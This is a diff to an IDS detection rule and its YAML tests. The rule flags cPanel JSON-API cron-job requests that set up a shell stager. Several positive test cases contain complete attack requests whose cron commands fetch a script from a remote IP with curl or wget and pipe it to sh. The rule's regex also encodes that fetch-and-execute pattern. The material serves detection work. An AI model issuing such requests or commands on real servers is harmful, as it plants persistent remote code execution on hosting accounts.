@@ -1,7 +1,7 @@
 name: "MALWARE cPanel JSON-API Cron add_line Shell Stager Persistence"
 
 rule: >-
-  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE cPanel JSON-API Cron add_line shell stager persistence"; flow:to_server,established; http.method; content:"GET"; http.uri; content:"/json-api/cpanel?"; content:"cpanel_jsonapi_module=Cron"; fast_pattern; content:"cpanel_jsonapi_func=add_line"; content:"command="; pcre:"/command=[^&]*(?:RCEOK|%2Fslw|%2Fslt|public_html%2F\.s\.txt)/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/highway-to-vshell-cpanel-cron-jobs-a-docker-upload-and-snowlight.md; classtype:attempted-admin; sid:1000898005; rev:2; metadata:created_at 2026_10_21, updated_at 2026_11_23, deployment Ingress;)
+  alert http $EXTERNAL_NET any -> $HOME_NET any (msg:"CYFAR MALWARE cPanel JSON-API Cron add_line shell stager persistence"; flow:to_server,established; http.uri; content:"/json-api/cpanel?"; content:"cpanel_jsonapi_module=Cron"; fast_pattern; content:"cpanel_jsonapi_func=add_line"; content:"command="; pcre:"/command=.{0,1500}?(?:RCEOK|\/sl[wt](?![A-Za-z0-9._\/-])|public_html\/\.s\.txt|(?:curl|wget)\b(?>[^|]{0,400}?http:\/\/)(?:[^|]{0,400}+\|\|){0,2}+[^|]{0,400}+\|[+ ]*(?:ba|da|z)?sh\b)/i"; reference:url,github.com/boredchilada/cyfar-detections/blob/main/actors/highway-to-vshell-cpanel-cron-jobs-a-docker-upload-and-snowlight.md; classtype:attempted-admin; sid:1000898005; rev:3; metadata:created_at 2026_10_21, updated_at 2026_12_12, deployment Ingress;)
 
 tests:
   - name: "positive-captured-cpanel-cron-addline-slw"
@@ -32,3 +32,150 @@ tests:
       uri: "/cpsess1234567890/json-api/listaccts?api.version=1"
       host: "10.0.0.25:2087"
       port: 8080
+
+  - name: "positive-add-line-slw-pipe-sh-with-marker"
+    expected_sids: [1000898005]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess4829173650/json-api/cpanel?cpanel_jsonapi_user=svcq7k2m9&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=echo+RCEOK+%24%28id+-u%29%40%24%28hostname%29+%3E%2Fhome%2Fsvcq7k2m9%2Fpublic_html%2F.s.txt+2%3E%261%3B+%28curl+-fsSL+-m180+http%3A%2F%2F92.119.178.59%3A8988%2Fslw%7C%7Cwget+-T180+-q+http%3A%2F%2F92.119.178.59%3A8988%2Fslw%29%7Csh+%3E%3E%2Fhome%2Fsvcq7k2m9%2Fpublic_html%2F.s.txt+2%3E%261%3B+echo+RC%3A%24%3F+%3E%3E%2Fhome%2Fsvcq7k2m9%2Fpublic_html%2F.s.txt&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "203.0.113.40:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0 Safari/537.36"
+        Accept: "*/*"
+        Accept-Encoding: "gzip, deflate"
+        Connection: "keep-alive"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+
+  - name: "positive-add-line-slw-encoded-without-marker"
+    expected_sids: [1000898005]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess4829173650/json-api/cpanel?cpanel_jsonapi_user=svcq7k2m9&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-fsSL+http%3A%2F%2F92.119.178.59%3A8988%2Fslw%7Csh&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "203.0.113.40:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Chrome/123.0"
+        Accept: "*/*"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+
+  - name: "positive-add-line-slw-unencoded-slashes-without-marker"
+    expected_sids: [1000898005]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess4829173650/json-api/cpanel?cpanel_jsonapi_user=svcq7k2m9&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=(curl+-fsSL+-m180+http://92.119.178.59:8988/slw%7C%7Cwget+-T180+-q+http://92.119.178.59:8988/slw)%7Csh&minute=*&hour=*&day=*&month=*&weekday=*"
+      host: "203.0.113.40:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Chrome/123.0"
+        Accept: "*/*"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+
+  - name: "positive-add-line-plain-http-fetch-piped-to-sh"
+    expected_sids: [1000898005]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess4829173650/json-api/cpanel?cpanel_jsonapi_user=svcq7k2m9&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=%28curl+-fsSL+http%3A%2F%2F203.0.113.77%2Fi.sh%7C%7Cwget+-qO-+http%3A%2F%2F203.0.113.77%2Fi.sh%29%7Csh&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "203.0.113.40:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Chrome/123.0"
+        Accept: "*/*"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+
+  - name: "negative-add-line-curl-wp-cron"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess7712093845/json-api/cpanel?cpanel_jsonapi_user=acme&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-fsS+-m+180+%27https%3A%2F%2Facme.example.com%2Fwp-cron.php%3Fdoing_wp_cron%27+%3E%2Fdev%2Fnull+2%3E%261&minute=%2A%2F15&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "cp1.hosting.example:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+        Cookie: "whostmgrsession=root%3AAb12Cd34Ef56Gh78%2C9f8e7d6c5b4a39281706f5e4d3c2b1a0"
+
+  - name: "negative-add-line-https-curl-to-devnull"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess7712093845/json-api/cpanel?cpanel_jsonapi_user=acme&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-fsS+https%3A%2F%2Facme.example.com%2Fjob.php+-o+%2Fdev%2Fnull&minute=%2A%2F5&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "cp1.hosting.example:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Chrome/123.0"
+        Accept: "*/*"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+
+  - name: "negative-add-line-https-installer-piped-to-sh"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess7712093845/json-api/cpanel?cpanel_jsonapi_user=acme&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-fsSL+https%3A%2F%2Fget.vendor.example%2Fupdate.sh%7Csh&minute=0&hour=3&day=%2A&month=%2A&weekday=%2A"
+      host: "cp1.hosting.example:2087"
+      headers:
+        User-Agent: "Mozilla/5.0 (X11; Linux x86_64) Chrome/123.0"
+        Accept: "*/*"
+        Cookie: "whostmgrsession=%3AKs9dPq2Vx3HmT7bR"
+
+  - name: "positive-add-line-wget-piped-to-bash-with-spaces"
+    expected_sids: [1000898005]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess1234567890/json-api/cpanel?cpanel_jsonapi_user=alice&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=wget+-qO-+http%3A%2F%2F203.0.113.9%2Fx+%7C+bash&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "10.0.0.25:2087"
+      headers:
+        Cookie: "whostmgrsession=%3Atest"
+
+  - name: "positive-add-line-long-command-with-repeated-curl-fragments"
+    expected_sids: [1000898005]
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess1234567890/json-api/cpanel?cpanel_jsonapi_user=alice&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+curl+http%3A%2F%2Fx+%7Csh&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "10.0.0.25:2087"
+      headers:
+        Cookie: "whostmgrsession=%3Atest"
+
+  - name: "negative-add-line-http-curl-to-file-then-unrelated-pipe"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess1234567890/json-api/cpanel?cpanel_jsonapi_user=alice&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=curl+-s+http%3A%2F%2F127.0.0.1%2Fping+-o+%2Ftmp%2Fp%3B+cat+%2Ftmp%2Fp+%7C+grep+ok&minute=%2A&hour=%2A&day=%2A&month=%2A&weekday=%2A"
+      host: "10.0.0.25:2087"
+      headers:
+        Cookie: "whostmgrsession=%3Atest"
+
+  - name: "negative-add-line-path-that-only-starts-with-slt"
+    expected_sids: []
+    request:
+      client_ip: 198.51.100.10
+      server_ip: 10.0.0.25
+      port: 2087
+      method: GET
+      uri: "/cpsess1234567890/json-api/cpanel?cpanel_jsonapi_user=alice&cpanel_jsonapi_module=Cron&cpanel_jsonapi_func=add_line&cpanel_jsonapi_apiversion=2&command=%2Fopt%2Fslt%2Fbin%2Fbackup+--daily&minute=0&hour=2&day=%2A&month=%2A&weekday=%2A"
+      host: "10.0.0.25:2087"
+      headers:
+        Cookie: "whostmgrsession=%3Atest"
